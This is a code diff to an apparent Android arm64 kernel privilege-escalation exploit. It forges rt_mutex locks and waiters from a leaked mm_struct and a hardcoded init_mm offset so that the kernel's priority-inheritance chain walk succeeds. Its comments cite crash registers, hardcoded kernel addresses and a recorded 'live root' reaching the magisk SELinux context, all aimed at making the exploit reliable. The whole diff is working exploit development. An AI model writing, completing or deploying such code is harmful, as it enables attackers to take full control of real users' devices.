@@ -1,0 +1,125 @@
+--- a/src/core/util.c
++++ b/src/core/util.c
+@@ -297,6 +297,56 @@
+ 
+ uintptr_t page_base;
+ uintptr_t last_mm_struct;
++
++/* ---- LOCK_MM: point the forged waiter's `lock` at a KNOWN kernel address ---
++ *
++ * struct mm_struct + 0x330 reads as a self-consistent rt_mutex_base:
++ *   +0x330 core_state   -> wait_lock      (0 when not dumping)
++ *   +0x338 ioctx_lock   -> waiters.rb_node (0 when no AIO)
++ *   +0x340 ioctx_table  -> waiters.rb_leftmost (0 when no AIO)
++ *   +0x348 owner        -> owner = mm->owner, a REAL task_struct
++ * i.e. an already-existing, known-address, self-consistent lock that KernelSnitch
++ * already leaked -- so the PI walk does NOT depend on winning the reclaimed page
++ * back from the page allocator.
++ *
++ * WHY THIS IS BEING PUT BACK (measured 2026-10-20, shots c9/c10):
++ * c9's pstore was
++ *     pc : rt_mutex_adjust_prio_chain+0x4b8
++ *     x27: ffffff806c090e80        <- page + 0xE80, NOT our fake_lock
++ *     x0 : 0000007fe3108f87        <- a USER-space AT_* pointer
++ * 0xE80 = 3*0x400 + 0x280 is the 4th mm_struct's saved_auxv inside a 16 KiB
++ * order-2 slab: the page was never handed back by the reclaim, so the "lock" the
++ * walk dereferenced was mm_struct bytes.  The page template was never at fault.
++ * That is round150's "~20% reclaim wall" and round151/152 already named it.
++ *
++ * The ONE recorded live root (logs/rn-base1-app.log, 2026-10-13 21:20) differs
++ * from this baseline in exactly two printed lines -- and NEITHER of them exists
++ * anywhere in the gl226 tree:
++ *     [-] lock override: fake_lock=ffffff8049fb4330 (= leaked mm + 0x330)
++ *     [-] task override: fake_task=ffffff805e310000 fake_task2=... (real pool tasks)
++ * Every other observable matched this tree line for line (route=multicast,
++ * mcast_off=96, waiter=base+0x1180, value=base+0x100, consumer cpu=2, main cpu=0).
++ * So the lock came from the leaked mm, NOT from the page, and that is the
++ * configuration that has actually reached `u:r:magisk:s0` on this device.
++ *
++ * The success condition at rt_mutex_top_waiter() is `*(lock + 0x10) == 0`
++ * (rb_leftmost); the leaked mm's empty ioctx tree gives that by construction,
++ * provided the target process has no AIO open.
++ *
++ * init_mm + 0x330 stays available for A/B via GHOSTLOCK_LOCK_SRC=initmm.
++ *   init_mm = 0xffffffc00ac066d8, _text = 0xffffffc008000000  => +0x02C066D8
++ * (cross-checked in this tree against `T init_mm` in fw/nm.txt). */
++#define DACE_INIT_MM_IMAGE (KIMAGE_TEXT_BASE + 0x02C066D8ULL)
++#define LOCK_MM_DELTA 0x330UL
++
++static uintptr_t lock_mm_addr(void) {
++  const char *src = getenv("GHOSTLOCK_LOCK_SRC");
++  if (src && strcmp(src, "initmm") == 0)
++    return data_addr(DACE_INIT_MM_IMAGE) + LOCK_MM_DELTA;
++  if (last_mm_struct) return last_mm_struct + LOCK_MM_DELTA;
++  return data_addr(DACE_INIT_MM_IMAGE) + LOCK_MM_DELTA;
++}
++
+ uintptr_t fake_lock;
+ /* Second route tree (slot 1) inside the same page; see LOCK2_OFF. */
+ uintptr_t fake_lock2;
+@@ -344,6 +394,7 @@
+ int g_walk_seq = 0;
+ 
+ uintptr_t g_route_owner[2] = { 0, 0 };
++uintptr_t g_lock_mm_task[2] = { 0, 0 };
+ 
+ void set_route_owners(uintptr_t slot0_owner, uintptr_t slot1_owner) {
+   g_route_owner[0] = slot0_owner;
+@@ -357,6 +408,33 @@
+   fake_lock = page_base + (slot ? LOCK2_OFF : LOCK_OFF);
+   fake_w0   = page_base + (slot ? W02_OFF : W0_OFF);
+   fake_task = page_base + (slot ? FAKE_TASK2_OFF : FAKE_TASK_OFF);
++  /* SLOT 1 MUST KEEP THE PAGE'S OWN LOCK2_OFF LOCK.  One walk is destructive
++   * (rt_mutex_dequeue/enqueue rewrite &lock->waiters.rb_node and rb_leftmost,
++   * and the erase consumes the entry), so handing the second pass the SAME lock
++   * trips rt_mutex_top_waiter()'s BUG_ON(w->lock != lock) --
++   * kernel/locking/rtmutex_common.h:118, measured 2026-10-15 (wq2/wq3).
++   * Only the FIRST route of a stage borrows the mm lock. */
++  /* ON BY COMPILATION, NOT BY ENV -- deliberately.
++   * The app parses runner_env as ONE line and takes the first key only, so a
++   * GHOSTLOCK_LOCK_MM key delivered through `--es runner_env` is unreliable
++   * (measured: 2 of 9 arrivals).  The recorded live root had it ON, so the
++   * state that has actually reached u:r:magisk:s0 on this device is the one
++   * that gets compiled in.  The printed line is the witness: if it shows
++   * "= page + LOCK_OFF" the override did not happen. */
++  if (1) {
++    uintptr_t lk = lock_mm_addr();
++    if (lk && slot == 0) fake_lock = lk;
++    /* ... and the waiter's `task` must not be the page either: the walk's
++     * try_to_wake_up() would touch fake_task->pi_lock, which lives in the
++     * payload page. */
++    if (g_lock_mm_task[slot]) fake_task = g_lock_mm_task[slot];
++    pr_warning("lock override: fake_lock=%016zx (= %s + 0x330)\n",
++               (size_t)fake_lock,
++               (getenv("GHOSTLOCK_LOCK_SRC") &&
++                strcmp(getenv("GHOSTLOCK_LOCK_SRC"), "initmm") == 0)
++                   ? "init_mm(linear, rb_leftmost=0 by construction)"
++                   : "leaked mm");
++  }
+   pr_info("route slot=%d lock=%016zx w0=%016zx task=%016zx\n", slot,
+           (size_t)fake_lock, (size_t)fake_w0, (size_t)fake_task);
+ }
+@@ -1816,6 +1894,23 @@
+             put32(p, S_W0 + FAKE_WAITER_WAKE_STATE_OFF, 0);
+             put64(p, S_W0 + FAKE_WAITER_WW_CTX_OFF, 0);
+           }
++          /* TASK OVERRIDE (live root, logs/rn-base1-app.log 2026-10-13 21:20:
++           *     [-] task override: fake_task=ffffff805e310000 ... (real pool tasks))
++           * The page TEMPLATE already uses a real task here (S_TASKP), but under
++           * the mm-lock override the STAMP must agree with it, or the walk's
++           * try_to_wake_up() dereferences <page>+FAKE_TASK_OFF+0x884 -- i.e. the
++           * payload page, whose contents are only ours if the reclaim won.
++           * Recorded BRK from getting that wrong:
++           *     pc : queued_spin_lock_slowpath+0x308   lr : try_to_wake_up+0x404
++           *     x0 : <page>+0x1b04  (= fake_task->pi_lock)
++           * Both stamps therefore point at real owner-pool tasks and the payload
++           * page stops being dereferenced for the task at all. */
++          g_lock_mm_task[slot] = slot ? waiter_task2 : waiter_task;
++          fake_task  = waiter_task;
++          fake_task2 = waiter_task2;
++          pr_warning("task override: fake_task=%016zx fake_task2=%016zx "
++                     "(real owner-pool tasks)\n",
++                     (size_t)fake_task, (size_t)fake_task2);
+           put32(p, S_TASK + FAKE_TASK_USAGE_OFF, 0x100);
+           put32(p, S_TASK + ft_prio_off, FAKE_TASK_PRIO);
+           put32(p, S_TASK + ft_nprio_off, FAKE_TASK_PRIO);
